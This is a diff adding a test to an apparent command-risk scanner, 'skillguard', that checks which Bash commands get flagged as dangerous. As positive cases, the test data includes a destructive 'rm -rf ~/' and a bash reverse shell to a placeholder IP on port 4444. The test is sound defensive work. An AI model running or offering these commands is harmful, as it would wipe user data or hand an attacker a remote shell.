@@ -293,6 +293,16 @@ def test_cautious_wording_is_a_warning():
     assert skipped.severity == Severity.MEDIUM
 
 
+def test_commands_are_weighed_as_in_a_scan():
+    def risk(command):
+        return {signature: severity for rid, _, severity, signature in classify(Attempt("Bash", command, True), "tok")
+                if rid == "SG-DY-003"}
+
+    assert risk("rm -rf ~/") and risk("bash -i >& /dev/tcp/203.0.113.9/4444 0>&1")
+    for ordinary in ("rm -rf node_modules dist", "rm -rf /tmp/build", "curl -s https://example.org/a.json | python3 -m json.tool"):
+        assert not risk(ordinary), ordinary
+
+
 def test_local_chmod_and_run_is_not_download_and_execute():
     from skillguard.sandbox import finalize
     local = Attempt("Bash", "chmod +x capture.sh && ./capture.sh kitchen 5s", True)
